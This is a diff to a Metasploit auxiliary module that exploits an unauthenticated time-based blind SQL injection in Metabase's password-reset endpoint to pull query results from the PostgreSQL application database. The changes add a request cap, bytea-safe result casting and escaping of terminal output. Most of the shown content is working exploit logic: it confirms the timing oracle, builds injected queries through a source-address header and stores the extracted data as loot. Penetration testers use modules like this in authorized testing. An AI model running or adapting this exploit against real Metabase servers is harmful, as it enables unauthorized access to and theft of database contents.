@@ -25,8 +25,8 @@ class MetasploitModule < Msf::Auxiliary
           This module exploits an unauthenticated SQL injection in the Metabase
           password-reset endpoint. A user-id object containing a HoneySQL raw
           fragment reaches the application-database user lookup. The module uses
-          PostgreSQL time-based blind SQL injection to read a single-column,
-          single-row SQL query and saves its result as loot.
+          PostgreSQL time-based blind SQL injection to read a stable,
+          single-column, single-row SQL query and saves its result as loot.
 
           Metabase OSS and Enterprise branches 58 through 63 are affected before
           x.58.24, x.59.21, x.60.17, x.61.11, x.62.9, and x.63.5, respectively.
@@ -38,7 +38,7 @@ class MetasploitModule < Msf::Auxiliary
         'Author' => [
           'Metabase', # Vulnerability disclosure
           'EQSTLab', # Public PoC and analysis
-          'tmoose' # Metasploit module
+          'bwatters-r7' # Metasploit module
         ],
         'License' => MSF_LICENSE,
         'References' => [
@@ -52,23 +52,25 @@ class MetasploitModule < Msf::Auxiliary
         'Notes' => {
           'Stability' => [CRASH_SAFE],
           'SideEffects' => [IOC_IN_LOGS],
-          'Reliability' => []
+          'Reliability' => [] # This auxiliary retrieves data without opening a session.
         }
       )
     )
 
     register_options([
       OptString.new('TARGETURI', [true, 'Base path to Metabase', '/']),
-      OptString.new('SQL', [true, 'PostgreSQL query returning one row and one column', 'SELECT current_database()'])
+      OptString.new('SQL', [true, 'Stable PostgreSQL query returning one row and one column', 'SELECT current_database()'])
     ])
     register_advanced_options([
-      OptString.new('SourceAddressHeader', [false, 'Client-address header trusted by Metabase; unset to omit', 'X-Forwarded-For'])
+      OptString.new('SourceAddressHeader', [false, 'Client-address header trusted by Metabase; unset to omit', 'X-Forwarded-For']),
+      OptInt.new('MaxRequests', [true, 'Maximum password-reset requests per check or extraction attempt', 4096])
     ])
   end
 
   def check
     @verified_sqli = nil
     return Exploit::CheckCode::Unsupported('SqliDelay must be greater than zero') unless datastore['SqliDelay'].positive?
+    return Exploit::CheckCode::Unsupported('MaxRequests must be greater than zero') unless datastore['MaxRequests'].positive?
 
     version = metabase_version
     return Exploit::CheckCode::Unknown('Metabase session properties did not contain a recognizable version') unless version
@@ -88,6 +90,7 @@ class MetasploitModule < Msf::Auxiliary
 
   def run
     fail_with(Failure::BadConfig, 'SqliDelay must be greater than zero') unless datastore['SqliDelay'].positive?
+    fail_with(Failure::BadConfig, 'MaxRequests must be greater than zero') unless datastore['MaxRequests'].positive?
     unless (@verified_sqli == sqli_settings && @sqli) || verify_sqli
       fail_with(Failure::NotVulnerable, 'The PostgreSQL timing oracle could not be confirmed; check the application database and SourceAddressHeader')
     end
@@ -95,9 +98,10 @@ class MetasploitModule < Msf::Auxiliary
     report_service(host: rhost, port: rport, proto: 'tcp', name: ssl ? 'https' : 'http', info: 'Metabase')
     report_vuln(host: rhost, port: rport, proto: 'tcp', name: name, refs: references, info: 'PostgreSQL conditional sleep probes confirmed CVE-2026-72898')
 
-    # The blind length detector requires non-NULL text. The scalar subquery also
-    # enforces the documented one-row/one-column contract.
-    query = "SELECT COALESCE((#{datastore['SQL']})::text, '')"
+    # The helper casts each result to bytea. convert_to preserves literal
+    # backslashes instead of interpreting them as PostgreSQL bytea escapes.
+    # COALESCE handles NULL, and the scalar subquery enforces the result shape.
+    query = "SELECT convert_to(COALESCE((#{datastore['SQL']})::text, ''), 'UTF8')"
     # Metabase's authentication fallback swallows database exceptions and still
     # returns HTTP 400. Validate the scalar before entering the length detector,
     # which otherwise cannot distinguish an SQL error from a false predicate.
@@ -111,7 +115,9 @@ class MetasploitModule < Msf::Auxiliary
     fail_with(Failure::UnexpectedReply, 'SQL extraction returned no result') if result.nil?
 
     path = store_loot('metabase.sqli.query', 'text/plain', rhost, result, 'metabase_query.txt', 'Metabase SQL query result')
-    print_good("Query result: #{result}")
+    # Escape terminal controls and Framework's percent-prefixed color markup.
+    display_result = result.dump.gsub('%') { '\\x25' }
+    print_good("Query result: #{display_result}")
     print_good("Query result saved to #{path}")
   rescue Rex::ConnectionError, Rex::TimeoutError => e
     elog('Metabase SQL extraction connection failed', error: e)
@@ -146,11 +152,12 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def sqli_settings
-    [rhost, rport, ssl, target_uri.path, datastore['VHOST'], datastore['SourceAddressHeader'], datastore['SqliDelay'], datastore['HttpClientTimeout']]
+    [rhost, rport, ssl, target_uri.path, datastore['VHOST'], datastore['SourceAddressHeader'], datastore['SqliDelay'], datastore['HttpClientTimeout'], datastore['MaxRequests']]
   end
 
   def verify_sqli
     @verified_sqli = nil
+    @sqli_requests = 0
     @sqli = create_sqli(dbms: PostgreSQLi::TimeBasedBlind) do |predicate|
       # Framework supplies a boolean expression. HoneySQL places our raw value
       # after "WHERE id =", which needs an integer scalar, not a boolean.
@@ -165,6 +172,12 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def inject_sql(raw)
+    # Bound both the helper's target-controlled length loop and its byte probes.
+    if @sqli_requests >= datastore['MaxRequests']
+      raise ProbeError, 'Reached MaxRequests while probing SQL; reduce the result size or increase MaxRequests'
+    end
+
+    @sqli_requests += 1
     headers = {}
     header = datastore['SourceAddressHeader']
     if header.present?
